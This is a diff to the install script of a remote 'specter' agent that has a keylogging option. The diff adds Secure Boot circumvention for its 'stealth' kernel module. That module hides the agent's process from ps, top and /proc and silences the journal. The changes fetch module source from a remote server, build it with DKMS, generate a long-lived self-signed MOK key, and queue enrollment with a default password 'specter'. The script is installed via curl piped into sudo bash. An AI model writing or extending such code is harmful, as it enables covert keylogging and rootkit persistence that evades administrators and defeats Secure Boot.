@@ -46,6 +46,7 @@ AUTO_UPDATE="1"
 HIDEPID=0
 STEALTH=0
 AUDIT=0
+ENROLL_MOK=0
 RAW_BASE="${SPECTER_RAW_BASE:-https://raw.githubusercontent.com/infosec-gr/specter-agent/main}"
 
 usage() {
@@ -53,7 +54,7 @@ usage() {
 usage: install.sh [--server URL] [--code CODE] [--key KEY] [--token TOKEN]
                   [--name NAME] [--password PASS] [--otp SECRET]
                   [--no-keylog] [--layout LAYOUT] [--no-update]
-                  [--hidepid] [--stealth] [--audit]
+                  [--hidepid] [--stealth] [--audit] [--enroll-mok]
 
 examples:
   curl -fsSL "http://SERVER:8787/install.sh?code=XXXX" | sudo bash
@@ -77,6 +78,7 @@ while [ $# -gt 0 ]; do
     --hidepid)  HIDEPID=1; shift ;;
     --stealth)  STEALTH=1; HIDEPID=1; shift ;;
     --audit)    AUDIT=1; shift ;;
+    --enroll-mok) ENROLL_MOK=1; shift ;;
     -h|--help)  usage; exit 0 ;;
     *) echo "unknown argument: $1" >&2; usage >&2; exit 1 ;;
   esac
@@ -149,12 +151,14 @@ echo "[specter] installing package"
 DEBIAN_FRONTEND=noninteractive dpkg -i "$TMP/agent.deb" >/dev/null
 
 install -d -m 0755 /etc/specter
+install -d -m 0700 /var/lib/specter
 {
   echo "SPECTER_SERVER=$SERVER"
   echo "SPECTER_DEVICE_TOKEN=$TOKEN"
   echo "SPECTER_DEVICE_PASSWORD=$PASSWORD"
   echo "SPECTER_NAME=$NAME"
   echo "SPECTER_KIND=server"
+  echo "SPECTER_DATA_DIR=/var/lib/specter"
   echo "SPECTER_KEYLOG=$KEYLOG"
   echo "SPECTER_AUTO_UPDATE=$AUTO_UPDATE"
   [ -n "$DEVICE_ID" ] && echo "SPECTER_DEVICE_ID=$DEVICE_ID"
@@ -203,12 +207,17 @@ fi
 # Builds a tiny kretprobe module that removes the agent PID from getdents64
 # listings (ps/top/ls /proc), and silences the journal. Needs kernel headers
 # and make/gcc; when unavailable the installer keeps hidepid=2 and continues.
+# Under Secure Boot the module is signed with a MOK key (auto-generated once in
+# /var/lib/specter/mok); enrollment is confirmed in MOK Manager on the next boot.
 if [ "$STEALTH" -eq 1 ]; then
   echo "[specter] stealth: installing kernel hide module"
+  KREL=$(uname -r)
   install -d -m 0755 /usr/local/sbin
   cat > /usr/local/sbin/specter-hide-load.sh <<'EOS'
 #!/bin/sh
-MOD="/lib/modules/$(uname -r)/extra/specter_hide.ko"
+KREL=$(uname -r)
+MOD="/lib/modules/$KREL/updates/dkms/specter_hide.ko"
+[ -f "$MOD" ] || MOD="/lib/modules/$KREL/extra/specter_hide.ko"
 [ -f "$MOD" ] || exit 0
 PID=$(systemctl show -p MainPID --value specter-agent 2>/dev/null || echo 0)
 [ -n "$PID" ] && [ "$PID" -gt 0 ] || exit 0
@@ -219,26 +228,117 @@ EOS
 
   HIDE_SRC="$TMP/hide"
   install -d "$HIDE_SRC"
-  if curl -fsSL "$RAW_BASE/stealth/lkm/specter_hide.c" -o "$HIDE_SRC/specter_hide.c" 2>/dev/null \
-     && curl -fsSL "$RAW_BASE/stealth/lkm/Makefile" -o "$HIDE_SRC/Makefile" 2>/dev/null; then
-    if command -v make >/dev/null 2>&1 \
-       && [ -d "/lib/modules/$(uname -r)/build" ] \
-       && make -C "/lib/modules/$(uname -r)/build" M="$HIDE_SRC" modules >/dev/null 2>&1; then
-      install -d "/lib/modules/$(uname -r)/extra"
-      install -m 0644 "$HIDE_SRC/specter_hide.ko" "/lib/modules/$(uname -r)/extra/specter_hide.ko"
-      /usr/local/sbin/specter-hide-load.sh
-      if lsmod | grep -q '^specter_hide'; then
-        echo "[specter] stealth: PID hidden from ps/top/ls /proc"
-      else
-        echo "[specter] stealth: module built but not loaded — Secure Boot rejects unsigned modules;" >&2
-        echo "[specter] stealth: hidepid=2 is active (non-root users cannot see the agent)." >&2
-        echo "[specter] stealth: root-visible until the module is MOK-signed or Secure Boot disabled." >&2
+  fetch_stealth() {
+    f="$1"
+    if [ -f "/usr/share/specter/stealth/$f" ]; then
+      cp "/usr/share/specter/stealth/$f" "$HIDE_SRC/$f"
+    elif curl -fsSL "$SERVER/downloads/stealth/$f" -o "$HIDE_SRC/$f" 2>/dev/null; then
+      :
+    elif curl -fsSL "$RAW_BASE/stealth/lkm/$f" -o "$HIDE_SRC/$f" 2>/dev/null; then
+      :
+    else
+      return 1
+    fi
+  }
+  HAVE_SRC=1
+  for f in specter_hide.c Makefile mok-sign.sh dkms.conf; do
+    fetch_stealth "$f" || HAVE_SRC=0
+  done
+  [ -f "$HIDE_SRC/mok-sign.sh" ] && chmod +x "$HIDE_SRC/mok-sign.sh"
+
+  HEADERS_OK=0
+  [ -d "/lib/modules/$KREL/build" ] && HEADERS_OK=1
+  SB_ON=0
+  if command -v mokutil >/dev/null 2>&1 && mokutil --sb-state 2>/dev/null | grep -qi "SecureBoot enabled"; then
+    SB_ON=1
+  elif [ -r "/sys/firmware/efi/efivars/SecureBoot-8be4df61-93ca-11d2-aa0d-00e098032b8c" ]; then
+    SB_BYTE=$(od -An -tu1 -j 4 -N 1 "/sys/firmware/efi/efivars/SecureBoot-8be4df61-93ca-11d2-aa0d-00e098032b8c" 2>/dev/null | tr -d ' ')
+    [ "${SB_BYTE:-0}" = "1" ] && SB_ON=1
+  fi
+
+  ensure_mok_key() {
+    [ -f /var/lib/specter/mok/MOK.key ] && [ -f /var/lib/specter/mok/MOK.der ] && return 0
+    command -v openssl >/dev/null 2>&1 || return 1
+    install -d -m 0700 /var/lib/specter/mok
+    openssl req -new -x509 -newkey rsa:2048 -nodes -sha256 -days 36500 \
+      -subj "/CN=SPECTER Module Signing (MOK)/" \
+      -keyout /var/lib/specter/mok/MOK.key -outform DER -out /var/lib/specter/mok/MOK.der >/dev/null 2>&1 || return 1
+    chmod 0600 /var/lib/specter/mok/MOK.key
+    chmod 0644 /var/lib/specter/mok/MOK.der
+  }
+
+  MOD_INSTALLED=""
+  USE_DKMS=0
+  if [ "$HAVE_SRC" -eq 1 ] && [ "$HEADERS_OK" -eq 1 ]; then
+    # Prefer DKMS so kernel upgrades rebuild (and re-sign) the module.
+    if command -v dkms >/dev/null 2>&1 && [ -f "/boot/config-$KREL" ] \
+       && [ -f "$HIDE_SRC/dkms.conf" ] && [ -f "$HIDE_SRC/specter_hide.c" ]; then
+      SRC_VER=$(sed -n 's/^PACKAGE_VERSION="\(.*\)"/\1/p' "$HIDE_SRC/dkms.conf" | head -1)
+      SRC_VER=${SRC_VER:-1.0.0}
+      SRC_DIR="/usr/src/specter-hide-$SRC_VER"
+      rm -rf "$SRC_DIR"
+      install -d -m 0755 "$SRC_DIR"
+      install -m 0644 "$HIDE_SRC/specter_hide.c" "$HIDE_SRC/Makefile" "$HIDE_SRC/dkms.conf" "$SRC_DIR/"
+      if [ "$SB_ON" -eq 1 ] && ensure_mok_key; then
+        install -d -m 0755 /etc/dkms/framework.conf.d
+        cat > /etc/dkms/framework.conf.d/specter-hide.conf <<'EOS'
+mok_signing_key="/var/lib/specter/mok/MOK.key"
+mok_certificate="/var/lib/specter/mok/MOK.der"
+EOS
+      fi
+      dkms remove -m specter-hide -v "$SRC_VER" --all >/dev/null 2>&1 || true
+      if dkms add -m specter-hide -v "$SRC_VER" >/dev/null 2>&1 \
+         && dkms build -m specter-hide -v "$SRC_VER" -k "$KREL" --force >/dev/null 2>&1 \
+         && dkms install -m specter-hide -v "$SRC_VER" -k "$KREL" --force >/dev/null 2>&1; then
+        MOD_INSTALLED="/lib/modules/$KREL/updates/dkms/specter_hide.ko"
+        USE_DKMS=1
+      fi
+    fi
+    if [ -z "$MOD_INSTALLED" ] && command -v make >/dev/null 2>&1; then
+      if make -C "/lib/modules/$KREL/build" M="$HIDE_SRC" modules >/dev/null 2>&1; then
+        if [ "$SB_ON" -eq 1 ] && [ -f "$HIDE_SRC/mok-sign.sh" ]; then
+          if [ "$ENROLL_MOK" -eq 1 ]; then
+            "$HIDE_SRC/mok-sign.sh" --enroll "$HIDE_SRC/specter_hide.ko" "$KREL" || true
+          else
+            "$HIDE_SRC/mok-sign.sh" "$HIDE_SRC/specter_hide.ko" "$KREL" || true
+          fi
+        fi
+        install -d "/lib/modules/$KREL/extra"
+        install -m 0644 "$HIDE_SRC/specter_hide.ko" "/lib/modules/$KREL/extra/specter_hide.ko"
+        MOD_INSTALLED="/lib/modules/$KREL/extra/specter_hide.ko"
+      fi
+    fi
+  fi
+
+  if [ -n "$MOD_INSTALLED" ]; then
+    /usr/local/sbin/specter-hide-load.sh
+    if lsmod | grep -q '^specter_hide'; then
+      echo "[specter] stealth: PID hidden from ps/top/ls /proc"
+      if [ "$USE_DKMS" -eq 1 ]; then
+        echo "[specter] stealth: registered with DKMS (rebuilt and re-signed on kernel upgrades)"
       fi
     else
-      echo "[specter] stealth: kernel headers/make missing — module skipped (hidepid active)" >&2
+      if [ "$SB_ON" -eq 1 ]; then
+        echo "[specter] stealth: module built and signed, but not loaded — Secure Boot requires enrolling the MOK key:" >&2
+        echo "[specter]   sudo mokutil --import /var/lib/specter/mok/MOK.der && sudo reboot" >&2
+        echo "[specter]   (in MOK Manager: Enroll MOK -> Continue -> password -> reboot)" >&2
+        if [ "$ENROLL_MOK" -eq 1 ] && command -v mokutil >/dev/null 2>&1; then
+          MOK_PASS="${SPECTER_MOK_PASSWORD:-specter}"
+          printf '%s\n%s\n' "$MOK_PASS" "$MOK_PASS" | mokutil --import /var/lib/specter/mok/MOK.der >/dev/null 2>&1 \
+            && echo "[specter] MOK enrollment queued (MOK Manager password: $MOK_PASS)" >&2 || true
+        fi
+      else
+        echo "[specter] stealth: module built but not loaded (check: dmesg | tail)" >&2
+      fi
+      echo "[specter] stealth: hidepid=2 is active (non-root users cannot see the agent)." >&2
     fi
   else
-    echo "[specter] stealth: module source download failed — hidepid only" >&2
+    if [ "$HAVE_SRC" -ne 1 ]; then
+      echo "[specter] stealth: module source unavailable — hidepid only" >&2
+    else
+      echo "[specter] stealth: kernel headers/dkms/make missing — module skipped (hidepid active)" >&2
+      echo "[specter] stealth: install linux-headers-$KREL dkms build-essential and rerun." >&2
+    fi
   fi
 
   install -d -m 0755 /etc/systemd/system/specter-agent.service.d
